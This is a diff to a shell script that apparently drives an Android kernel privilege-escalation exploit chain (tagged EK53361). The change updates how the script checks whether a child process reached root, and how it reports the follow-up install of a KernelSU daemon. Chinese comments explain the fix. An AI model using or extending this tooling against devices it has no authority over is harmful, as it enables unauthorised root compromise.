@@ -262,10 +262,25 @@ if [ ! -s "$CHILD"_"$TOKEN".txt ]; then
   fi
   echo "EK53361_R5_WHY=$R5WHY"
 fi
-if [ -s "$CHILD"_"$TOKEN".txt ]; then
+# 9.66x（2026-12-17 KowSU 真机日志）：credchild 一旦拿到 uid 0，它落的 report 就是
+#   root:shell 0600 —— 本脚本自己是 shell（uid 2000），cat/grep 全是 Permission denied，
+#   旧代码据此报 R4 child_not_uid0，把「已经提权成功」误判成失败。
+#   判据改成两条任一成立：可读且含 uid=0 / 属主就是 root（只有 uid 0 能创建 root 属主文件）。
+CHF="$CHILD"_"$TOKEN".txt
+if [ -s "$CHF" ]; then
+  CH_UID=$(stat -c %u "$CHF" 2>/dev/null)
+  case "$CH_UID" in ''|*[!0-9]*) CH_UID=unknown ;; esac
+  echo "EK53361_CHILD_REPORT_UID=$CH_UID mode=$(stat -c %a "$CHF" 2>/dev/null) size=$(wc -c < "$CHF" 2>/dev/null)"
+  UID0=0
+  if [ -r "$CHF" ] && grep -q "uid=0" "$CHF" 2>/dev/null; then
+    UID0=1
+  elif [ "$CH_UID" = "0" ]; then
+    UID0=1
+    echo "EK53361_CHILD_REPORT=unreadable_root_owned"
+  fi
   echo "-- credchild report --"
-  cat "$CHILD"_"$TOKEN".txt
-  if grep -q "uid=0" "$CHILD"_"$TOKEN".txt; then
+  if [ -r "$CHF" ]; then cat "$CHF"; else echo "(root-only; owner uid $CH_UID mode $(stat -c %a "$CHF" 2>/dev/null))"; fi
+  if [ "$UID0" -eq 1 ]; then
     # uid=0 拿到后 credchild 会 exec sh post.sh 装 ksud；等它落 ksu.done 再判总体
     # slide: 引擎在 anchor 成功时写 /data/local/tmp/<dir>_slide（本轮改名后不再叫 cve53361_slide），
 # 这里统一抓一份到 $D/slide，post.sh 的 bindko 直接读，不依赖固定文件名。
@@ -307,14 +322,14 @@ echo "EK53361_STAGE=ksud"
     EP="/data/local/tmp/execprobe_$TOKEN.txt"
     if [ -f "$EP" ]; then
       echo "-- execprobe --"
-      cat "$EP"
+      if [ -r "$EP" ]; then cat "$EP"; else echo "EK53361_EXECPROBE_UNREADABLE=$(stat -c '%u %a' "$EP" 2>/dev/null)"; fi
     else
       echo "EK53361_EXECPROBE=missing $EP"
     fi
     PE="/data/local/tmp/postexec_$TOKEN.txt"
     if [ -f "$PE" ]; then
       echo "-- postexec --"
-      cat "$PE"
+      if [ -r "$PE" ]; then cat "$PE"; else echo "EK53361_POSTEXEC_UNREADABLE=$(stat -c '%u %a' "$PE" 2>/dev/null)"; fi
     else
       echo "EK53361_POSTEXEC=missing $PE"
     fi
@@ -327,7 +342,7 @@ echo "EK53361_STAGE=ksud"
     if [ -n "$PL" ]; then
       echo "EK53361_POSTLOG=$PL"
       echo "-- post.log --"
-      tail -n 160 "$PL"
+      if [ -r "$PL" ]; then tail -n 160 "$PL"; else echo "EK53361_POSTLOG_UNREADABLE=$(stat -c '%u %a' "$PL" 2>/dev/null)"; fi
     else
       echo "EK53361_POSTLOG=missing"
       echo "EK53361_LOGPATH=$(cat /data/local/tmp/ek53361_logpath 2>/dev/null)"
